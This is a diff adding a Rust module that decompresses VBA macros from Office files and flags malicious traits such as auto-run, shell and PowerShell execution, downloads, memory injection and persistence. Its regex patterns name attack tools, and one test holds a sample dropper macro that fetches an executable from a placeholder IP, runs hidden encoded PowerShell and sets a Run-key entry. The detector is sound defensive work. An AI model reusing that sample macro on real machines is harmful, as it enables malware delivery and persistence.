@@ -1,0 +1,609 @@
+//! Reads the VBA macros of an Office file and looks at what they do.
+//!
+//! A VBA project is a storage in an OLE file. Its `dir` stream lists the modules, and each
+//! module is a stream that holds the source of the macro in a packed form. The source is
+//! unpacked and searched for what macros in harmful documents do: start by themselves, run
+//! programs, load files from the network, call Windows directly.
+
+use crate::cfb;
+use crate::document::{DocumentFeatures, Macro};
+use regex::Regex;
+
+/// The largest source of one module that is unpacked.
+const LARGEST_SOURCE: usize = 8 << 20;
+/// How many characters of the source of one module are put into the report.
+const MOST_SOURCE_REPORTED: usize = 100_000;
+/// The most modules of one project that are read.
+const MOST_MODULES: usize = 2_000;
+
+/// Unpacks a packed stream of a VBA project. What can be unpacked of a broken stream is
+/// given back. `None` if the bytes do not start as such a stream does.
+pub fn decompress(data: &[u8], limit: usize) -> Option<Vec<u8>> {
+    if data.first() != Some(&1) {
+        return None;
+    }
+    let mut unpacked = Vec::new();
+    let mut at = 1;
+    while at + 2 <= data.len() && unpacked.len() < limit {
+        let header = u16::from_le_bytes([data[at], data[at + 1]]);
+        at += 2;
+        if header & 0x8000 == 0 {
+            // A chunk that is not packed: 4096 bytes as they are
+            let end = (at + 4096).min(data.len());
+            unpacked.extend_from_slice(&data[at..end]);
+            at = end;
+            continue;
+        }
+        let end = (at + (header & 0x0fff) as usize + 1).min(data.len());
+        let chunk_start = unpacked.len();
+        'chunk: while at < end {
+            let flags = data[at];
+            at += 1;
+            for bit in 0..8 {
+                if at >= end {
+                    break;
+                }
+                if flags >> bit & 1 == 0 {
+                    unpacked.push(data[at]);
+                    at += 1;
+                    continue;
+                }
+                if at + 2 > end {
+                    break 'chunk;
+                }
+                // A copy of bytes that were unpacked before. How many bits of the token give
+                // the distance depends on how much of the chunk is unpacked
+                let token = u16::from_le_bytes([data[at], data[at + 1]]) as usize;
+                at += 2;
+                let done = unpacked.len() - chunk_start;
+                let mut bits = 4;
+                while (1usize << bits) < done && bits < 12 {
+                    bits += 1;
+                }
+                let length = (token & (0xffff >> bits)) + 3;
+                let distance = (token >> (16 - bits)) + 1;
+                if distance > done {
+                    break 'chunk;
+                }
+                for _ in 0..length {
+                    unpacked.push(unpacked[unpacked.len() - distance]);
+                }
+            }
+        }
+        at = end;
+    }
+    unpacked.truncate(limit);
+    Some(unpacked)
+}
+
+/// Text as the bytes of a Windows code page say it. Every byte becomes one character, which
+/// keeps the words of the language as they are.
+fn text(bytes: &[u8]) -> String {
+    bytes.iter().map(|&byte| byte as char).collect()
+}
+
+/// A module as the `dir` stream lists it.
+#[derive(Debug, Default, Clone, PartialEq)]
+struct Listed {
+    name: String,
+    stream: String,
+    /// Where in the stream the packed source starts.
+    offset: usize,
+}
+
+/// The modules that an unpacked `dir` stream lists.
+fn listed(dir: &[u8]) -> Vec<Listed> {
+    let mut modules = Vec::new();
+    let mut module: Option<Listed> = None;
+    let mut at = 0;
+    while at + 6 <= dir.len() && modules.len() < MOST_MODULES {
+        let id = u16::from_le_bytes([dir[at], dir[at + 1]]);
+        let mut size =
+            u32::from_le_bytes([dir[at + 2], dir[at + 3], dir[at + 4], dir[at + 5]]) as usize;
+        if id == 0x0009 {
+            size = 6; // the version record states 4 and has 6 bytes
+        }
+        at += 6;
+        let Some(data) = dir.get(at..at.saturating_add(size)) else {
+            break;
+        };
+        at += size;
+        let wide = || {
+            let units: Vec<u16> = data
+                .chunks_exact(2)
+                .map(|pair| u16::from_le_bytes([pair[0], pair[1]]))
+                .collect();
+            String::from_utf16_lossy(&units)
+        };
+        match id {
+            0x0019 => {
+                modules.extend(module.take());
+                module = Some(Listed {
+                    name: text(data),
+                    ..Listed::default()
+                });
+            }
+            0x0047 => {
+                if let Some(module) = module.as_mut().filter(|_| !data.is_empty()) {
+                    module.name = wide();
+                }
+            }
+            0x001a => {
+                if let Some(module) = module.as_mut() {
+                    module.stream = text(data);
+                }
+            }
+            0x0032 => {
+                if let Some(module) = module.as_mut().filter(|_| !data.is_empty()) {
+                    module.stream = wide();
+                }
+            }
+            0x0031 if data.len() >= 4 => {
+                if let Some(module) = module.as_mut() {
+                    module.offset =
+                        u32::from_le_bytes([data[0], data[1], data[2], data[3]]) as usize;
+                }
+            }
+            0x002b => modules.extend(module.take()),
+            _ => {}
+        }
+    }
+    modules.extend(module);
+    modules
+}
+
+/// The modules of the VBA project in the storage `storage`: the name and the source of each.
+pub fn modules(file: &cfb::File, storage: &str) -> Vec<(String, String)> {
+    let path = |name: &str| match storage.is_empty() {
+        true => name.to_string(),
+        false => format!("{storage}/{name}"),
+    };
+    let mut found = Vec::new();
+    let dir = file
+        .stream(&path("dir"))
+        .and_then(|entry| decompress(&file.read(entry, LARGEST_SOURCE), LARGEST_SOURCE))
+        .unwrap_or_default();
+    for module in listed(&dir) {
+        let Some(entry) = file.stream(&path(&module.stream)) else {
+            continue;
+        };
+        let bytes = file.read(entry, LARGEST_SOURCE);
+        let source = bytes
+            .get(module.offset..)
+            .and_then(|packed| decompress(packed, LARGEST_SOURCE));
+        if let Some(source) = source {
+            found.push((module.name, text(&source)));
+        }
+    }
+    if !found.is_empty() {
+        return found;
+    }
+    // The list could not be read, or it was changed to mislead: the source of a module is
+    // found by how it starts. Packed, the first line of every module reads "\0Attribut"
+    for entry in &file.entries {
+        let lower = entry.name.to_ascii_lowercase();
+        if !entry.is_stream
+            || !entry.storage().eq_ignore_ascii_case(storage)
+            || lower == "dir"
+            || lower.starts_with("_vba_project")
+            || lower.starts_with("__srp_")
+        {
+            continue;
+        }
+        let bytes = file.read(entry, LARGEST_SOURCE);
+        let start = bytes
+            .windows(9)
+            .position(|window| window == b"\0Attribut")
+            .filter(|&at| at >= 3 && bytes[at - 3] == 1);
+        if let Some(source) = start.and_then(|at| decompress(&bytes[at - 3..], LARGEST_SOURCE)) {
+            found.push((entry.name.clone(), text(&source)));
+        }
+    }
+    found
+}
+
+/// What is searched in the source of a macro: the name of the indicator, what it says, its
+/// weight and the pattern.
+const SEARCHED: &[(&str, &str, i64, &str)] = &[
+    (
+        "auto_run_macro",
+        "A macro runs by itself when the file is opened or closed",
+        3,
+        r"(?im)^[ \t]*(?:(?:public|private|friend|static)[ \t]+)*(?:sub|function)[ \t]+((?:auto_?(?:open|close|exec|exit|new)|document_?(?:open|close|new|beforeclose)|workbook_(?:open|activate|beforeclose|close|windowactivate)|app_(?:documentopen|workbookopen)|\w+_(?:layout|painted)))\b",
+    ),
+    (
+        "macro_runs_program",
+        "A macro can run a program or a command",
+        5,
+        r#"(?i)(\b(?:shell|shellexecute[aw]?|shellexecuteex[aw]?|winexec|createprocess[aw]?|macscript|applescripttask)\b|wscript\.shell|shell\.application|win32_process(?:startup)?|\bpowershell(?:\.exe)?\b|\bcmd(?:\.exe)?[ \t]+/[ck]\b|\bcmd\.exe\b|\bmshta\b|\brundll32\b|\bregsvr32\b|\bcertutil\b|\bbitsadmin\b|\bwscript\.exe\b|\bcscript\b|\bschtasks\b|\bmsiexec\b)"#,
+    ),
+    (
+        "macro_downloads",
+        "A macro can load content from the network",
+        4,
+        r"(?i)(urldownloadtofile[aw]?|msxml2\.(?:server)?xmlhttp(?:\.\d\.\d)?|microsoft\.xmlhttp|winhttp\.winhttprequest(?:\.\d\.\d)?|\binternetopen(?:url)?[aw]?\b|\binternetreadfile\b|net\.webclient|\bdownloadfile\b|\bdownloadstring\b|invoke-webrequest|adodb\.stream|\bbitstransfer\b)",
+    ),
+    (
+        "macro_injects_code",
+        "A macro calls the Windows functions that are used to load and run code in memory",
+        6,
+        r"(?i)\b(virtualalloc(?:ex)?|virtualprotect(?:ex)?|writeprocessmemory|createremotethread|createthread|ntwritevirtualmemory|ntallocatevirtualmemory|queueuserapc|rtlcreateuserthread|enumsystemlocales[aw]?|heapcreate)\b",
+    ),
+    (
+        "macro_changes_security",
+        "A macro changes or reads the macro security settings of Office",
+        5,
+        r"(?i)(\bvbawarnings\b|\baccessvbom\b|\bprotectedview\b|disableattachmentsinpv|disableinternetfilesinpv|disableunsafelocationsinpv)",
+    ),
+    (
+        "macro_persistence",
+        "A macro can make something start again with Windows",
+        3,
+        r"(?i)(currentversion\\run(?:once)?\b|\\start menu\\programs\\startup|\.regwrite\b|\bregwrite\b)",
+    ),
+    (
+        "macro_calls_windows",
+        "A macro declares functions of Windows libraries",
+        0,
+        r#"(?im)^[ \t]*(?:(?:public|private)[ \t]+)?declare[ \t]+(?:ptrsafe[ \t]+)?(?:function|sub)[ \t]+(\w+[ \t]+lib[ \t]+"[^"\r\n]+")"#,
+    ),
+    (
+        "macro_writes_file",
+        "A macro can write or copy files",
+        1,
+        r"(?i)(\bfor[ \t]+(?:output|binary|append)\b|\.savetofile\b|\.createtextfile\b|\bfilecopy\b|scripting\.filesystemobject)",
+    ),
+];
+
+/// Reads the VBA project in the storage `storage` and notes what its macros do. `within`
+/// says where the project is, for the report.
+pub fn examine(features: &mut DocumentFeatures, within: &str, file: &cfb::File, storage: &str) {
+    let placed = |text: String| match within.is_empty() {
+        true => text,
+        false => format!("{within}: {text}"),
+    };
+    // A module without a line of its own, as every sheet has one, is left out
+    let is_empty = |source: &str| {
+        source.lines().all(|line| {
+            let line = line.trim();
+            line.is_empty() || line.to_ascii_lowercase().starts_with("attribute ")
+        })
+    };
+    let found = modules(file, storage);
+    if found.is_empty() {
+        features.found("vba_macros", "The file holds VBA macros", 5, storage);
+        features.analysis_notes.push(placed(
+            "the source of the macros could not be read".to_string(),
+        ));
+        return;
+    }
+    if found.iter().all(|(_, source)| is_empty(source)) {
+        features.found(
+            "empty_vba_project",
+            "The file has a VBA project without a line of macro in it",
+            0,
+            storage,
+        );
+        return;
+    }
+    features.found("vba_macros", "The file holds VBA macros", 5, storage);
+    let patterns: Vec<Regex> = SEARCHED
+        .iter()
+        .map(|searched| Regex::new(searched.3).expect("a fixed pattern"))
+        .collect();
+    let hidden = Regex::new(r"(?i)\b(?:chrw?|chrb)\$?[ \t]*\(").expect("a fixed pattern");
+    let reversed = Regex::new(r"(?i)\b(strreverse|callbyname)\b").expect("a fixed pattern");
+    let packed = Regex::new(r"[A-Za-z0-9+/=]{300,}").expect("a fixed pattern");
+
+    for (name, source) in found {
+        if is_empty(&source) {
+            continue;
+        }
+        for (searched, pattern) in SEARCHED.iter().zip(&patterns) {
+            for captured in pattern.captures_iter(&source) {
+                let what = captured.get(1).map_or("", |group| group.as_str());
+                let what = what.split_whitespace().collect::<Vec<_>>().join(" ");
+                features.found(
+                    searched.0,
+                    searched.1,
+                    searched.2,
+                    &format!("{name}: {what}"),
+                );
+            }
+        }
+        // Text that is put together from single characters, turned around or packed
+        let characters = hidden.find_iter(&source).count();
+        let mut ways = Vec::new();
+        // Many of them for the length of the source: a long macro has some for line ends
+        if characters >= 20 && characters * 500 >= source.len() {
+            ways.push(format!("{characters} calls of Chr"));
+        }
+        ways.extend(reversed.find(&source).map(|way| way.as_str().to_string()));
+        if let Some(long) = packed.find(&source) {
+            ways.push(format!("a packed text of {} characters", long.len()));
+        }
+        if !ways.is_empty() {
+            features.found(
+                "macro_obfuscation",
+                "A macro hides its text: it is put together from single characters, turned around or packed",
+                2,
+                &format!("{name}: {}", ways.join(", ")),
+            );
+        }
+
+        features.text.push_str(&source);
+        features.text.push('\n');
+        let cut: String = source.chars().take(MOST_SOURCE_REPORTED).collect();
+        // Every character of the source is one byte of the module
+        let bytes: Vec<u8> = source.chars().map(|character| character as u8).collect();
+        if bytes.len() > MOST_SOURCE_REPORTED {
+            features.analysis_notes.push(placed(format!(
+                "the source of {name} is longer than {MOST_SOURCE_REPORTED} characters: the report has its start"
+            )));
+        }
+        features.macros.push(Macro {
+            name: placed(name),
+            size: bytes.len() as u64,
+            sha256: crate::sha256_digest(&bytes),
+            source: cut,
+        });
+    }
+}
+
+#[cfg(test)]
+pub mod samples {
+    //! VBA projects for tests.
+
+    /// Packs bytes as a VBA project does, without looking for repeats.
+    pub fn compress(data: &[u8]) -> Vec<u8> {
+        let mut packed = vec![1u8];
+        for chunk in data.chunks(3000) {
+            let mut body = Vec::new();
+            for eight in chunk.chunks(8) {
+                body.push(0);
+                body.extend(eight);
+            }
+            let header = 0xb000 | (body.len() as u16 - 1);
+            packed.extend(header.to_le_bytes());
+            packed.extend(body);
+        }
+        packed
+    }
+
+    fn record(id: u16, data: &[u8]) -> Vec<u8> {
+        let mut record = id.to_le_bytes().to_vec();
+        record.extend((data.len() as u32).to_le_bytes());
+        record.extend(data);
+        record
+    }
+
+    /// The streams of a VBA project with the given modules: the name and the source of each.
+    /// The streams are named as they are inside the storage `storage`.
+    pub fn project(storage: &str, modules: &[(&str, &str)]) -> Vec<(String, Vec<u8>)> {
+        let mut dir = record(0x0001, &1u32.to_le_bytes());
+        dir.extend(record(0x0003, &1252u16.to_le_bytes()));
+        // The version record states 4 bytes and has 6
+        dir.extend([9, 0, 4, 0, 0, 0, 1, 0, 0, 0, 2, 0]);
+        dir.extend(record(0x000f, &(modules.len() as u16).to_le_bytes()));
+        let mut streams = Vec::new();
+        for (name, source) in modules {
+            let wide: Vec<u8> = name
+                .encode_utf16()
+                .flat_map(|unit| unit.to_le_bytes())
+                .collect();
+            dir.extend(record(0x0019, name.as_bytes()));
+            dir.extend(record(0x0047, &wide));
+            dir.extend(record(0x001a, name.as_bytes()));
+            dir.extend(record(0x0032, &wide));
+            // Before the source are bytes of the compiled macro
+            dir.extend(record(0x0031, &7u32.to_le_bytes()));
+            dir.extend(record(0x0021, &[]));
+            dir.extend(record(0x002b, &[]));
+            let mut stream = b"compile".to_vec();
+            stream.extend(compress(source.as_bytes()));
+            streams.push((format!("{storage}/{name}"), stream));
+        }
+        dir.extend(record(0x0010, &[]));
+        streams.push((format!("{storage}/dir"), compress(&dir)));
+        streams.push((format!("{storage}/_VBA_PROJECT"), vec![0xcc, 0x61]));
+        streams
+    }
+
+    /// An OLE file that is nothing but a VBA project, as `vbaProject.bin` is.
+    pub fn project_file(modules: &[(&str, &str)]) -> Vec<u8> {
+        let streams = project("VBA", modules);
+        let streams: Vec<(&str, &[u8])> = streams
+            .iter()
+            .map(|(name, bytes)| (name.as_str(), bytes.as_slice()))
+            .collect();
+        crate::cfb::samples::ole(&streams)
+    }
+}
+
+#[cfg(test)]
+mod tests {
+    use super::samples::{compress, project_file};
+    use super::*;
+
+    fn hex(text: &str) -> Vec<u8> {
+        let digits: Vec<u8> = text.bytes().filter(u8::is_ascii_hexdigit).collect();
+        digits
+            .chunks(2)
+            .map(|pair| u8::from_str_radix(std::str::from_utf8(pair).unwrap(), 16).unwrap())
+            .collect()
+    }
+
+    fn ids(features: &DocumentFeatures) -> Vec<&str> {
+        features
+            .indicators
+            .iter()
+            .map(|indicator| indicator.id.as_str())
+            .collect()
+    }
+
+    fn examined(modules: &[(&str, &str)]) -> DocumentFeatures {
+        let data = project_file(modules);
+        let file = cfb::File::open(&data).unwrap();
+        let mut features = DocumentFeatures::default();
+        examine(&mut features, "", &file, "VBA");
+        // That there are macros is said in every case
+        features
+            .indicators
+            .retain(|indicator| indicator.id != "vba_macros");
+        features
+    }
+
+    #[test]
+    fn packed_streams_are_unpacked() {
+        // The two examples of the description of the format
+        let normal = hex(
+            "01 2F B0 00 23 61 61 61 62 63 64 65 82 66 00 70 61 67 68 69 6A 01 38 08 61 6B 6C 00 30 6D 6E 6F 70 06 71 02 70 04 10 72 73 74 75 76 10 77 78 79 7A 00 3C",
+        );
+        assert_eq!(
+            decompress(&normal, 1 << 20).unwrap(),
+            b"#aaabcdefaaaaghijaaaaaklaaamnopqaaaaaaaaaaaarstuvwxyzaaa"
+        );
+        let repeated = hex("01 03 B0 02 61 45 00");
+        assert_eq!(decompress(&repeated, 1 << 20).unwrap(), [b'a'; 73]);
+        assert_eq!(decompress(&repeated, 10).unwrap(), [b'a'; 10]);
+
+        // A chunk that is not packed, and more than one chunk
+        let mut raw = vec![1u8, 0xff, 0x3f];
+        raw.extend([b'x'; 4096]);
+        raw.extend(&compress(b"end")[1..]);
+        let unpacked = decompress(&raw, 1 << 20).unwrap();
+        assert_eq!(unpacked.len(), 4099);
+        assert!(unpacked.ends_with(b"xend"));
+        let long: Vec<u8> = (0..10_000u32).map(|number| (number % 97) as u8).collect();
+        assert_eq!(decompress(&compress(&long), 1 << 20).unwrap(), long);
+
+        // Broken streams
+        assert!(decompress(b"", 10).is_none());
+        assert!(decompress(b"\x02abc", 10).is_none());
+        assert_eq!(
+            decompress(&[1, 0x03, 0xb0, 0x02, 0x61, 0x45], 100).unwrap(),
+            b"a"
+        );
+        assert_eq!(
+            decompress(&[1, 0x02, 0xb0, 0x01, 0x45, 0x00], 100).unwrap(),
+            b""
+        );
+        for length in 0..normal.len() {
+            decompress(&normal[..length], 1 << 20);
+        }
+    }
+
+    #[test]
+    fn the_modules_of_a_project_are_read() {
+        let features = examined(&[
+            ("ThisDocument", "Attribute VB_Name = \"ThisDocument\"\r\n"),
+            (
+                "Module1",
+                "Attribute VB_Name = \"Module1\"\r\nSub Hello()\r\n  MsgBox \"Hello\"\r\nEnd Sub\r\n",
+            ),
+        ]);
+        assert_eq!(ids(&features), Vec::<&str>::new());
+        // The module that has only the lines that every module has is left out
+        assert_eq!(features.macros.len(), 1);
+        let empty = examined(&[("Sheet1", "Attribute VB_Name = \"Sheet1\"\r\n\r\n")]);
+        assert_eq!(ids(&empty), ["empty_vba_project"]);
+        assert!(empty.macros.is_empty());
+        assert_eq!(features.macros[0].name, "Module1");
+        assert!(features.macros[0].source.contains("MsgBox \"Hello\""));
+        assert_eq!(features.macros[0].size, 71);
+        assert_eq!(features.macros[0].sha256.len(), 64);
+        assert!(features.text.contains("Sub Hello()"));
+    }
+
+    #[test]
+    fn what_macros_do_is_noted() {
+        let source = r#"Attribute VB_Name = "NewMacros"
+Private Declare PtrSafe Function URLDownloadToFileA Lib "urlmon" (ByVal a As Long) As Long
+Sub AutoOpen()
+    Dim sh As Object
+    Set sh = CreateObject("WScript.Shell")
+    URLDownloadToFileA 0, "http://198.51.100.7/a.exe", Environ("TEMP") & "\a.exe", 0, 0
+    sh.Run "powershell -w hidden -enc AAAA", 0
+    sh.RegWrite "HKCU\Software\Microsoft\Windows\CurrentVersion\Run\x", "a.exe"
+End Sub
+Private Sub Document_Open()
+    AutoOpen
+End Sub
+"#;
+        let features = examined(&[("NewMacros", source)]);
+        assert_eq!(
+            ids(&features),
+            [
+                "auto_run_macro",
+                "macro_runs_program",
+                "macro_downloads",
+                "macro_persistence",
+                "macro_calls_windows"
+            ]
+        );
+        assert_eq!(
+            features.indicators[0].evidence,
+            ["NewMacros: AutoOpen", "NewMacros: Document_Open"]
+        );
+        assert_eq!(
+            features.indicators[4].evidence,
+            ["NewMacros: URLDownloadToFileA Lib \"urlmon\""]
+        );
+        assert!(features.text.contains("http://198.51.100.7/a.exe"));
+
+        // Words inside other words are not taken for them
+        let harmless = "Attribute VB_Name = \"M\"\r\nSub Reshell()\r\n  x = Shell32Count + AutoOpenCount\r\n  ' cmdline for output\r\nEnd Sub\r\n";
+        assert_eq!(ids(&examined(&[("M", harmless)])), ["macro_writes_file"]);
+    }
+
+    #[test]
+    fn hidden_text_and_calls_into_memory_are_noted() {
+        let mut source =
+            String::from("Attribute VB_Name = \"M\"\r\nSub Workbook_Open()\r\n x = \"\"");
+        for number in 0..25 {
+            source.push_str(&format!(" & Chr({})", 65 + number));
+        }
+        source.push_str(
+            "\r\n p = VirtualAlloc(0, 4096, &H3000, &H40)\r\n y = StrReverse(x)\r\nEnd Sub\r\n",
+        );
+        let features = examined(&[("M", &source)]);
+        assert_eq!(
+            ids(&features),
+            ["auto_run_macro", "macro_injects_code", "macro_obfuscation"]
+        );
+        assert_eq!(
+            features.indicators[2].evidence,
+            ["M: 25 calls of Chr, StrReverse"]
+        );
+    }
+
+    #[test]
+    fn modules_are_found_when_the_list_is_broken() {
+        let source = "Attribute VB_Name = \"Hidden\"\r\nSub AutoExec()\r\nEnd Sub\r\n";
+        let mut module = b"compiled bytes".to_vec();
+        module.extend(compress(source.as_bytes()));
+        let data = cfb::samples::ole(&[
+            ("Macros/VBA/dir", b"not a list"),
+            ("Macros/VBA/Hidden", &module),
+            ("Macros/VBA/_VBA_PROJECT", b"\0Attribut"),
+            ("Macros/PROJECT", b"\x01\x00\x00\0Attribut"),
+        ]);
+        let file = cfb::File::open(&data).unwrap();
+        let mut features = DocumentFeatures::default();
+        examine(&mut features, "invoice.doc", &file, "Macros/VBA");
+        assert_eq!(ids(&features), ["vba_macros", "auto_run_macro"]);
+        assert_eq!(features.macros[0].name, "invoice.doc: Hidden");
+
+        // Nothing to read at all
+        let empty = cfb::samples::ole(&[("VBA/dir", b"")]);
+        let file = cfb::File::open(&empty).unwrap();
+        let mut features = DocumentFeatures::default();
+        examine(&mut features, "VBA", &file, "VBA");
+        assert!(features.macros.is_empty());
+        assert_eq!(ids(&features), ["vba_macros"]);
+        assert_eq!(
+            features.analysis_notes,
+            ["VBA: the source of the macros could not be read"]
+        );
+    }
+}
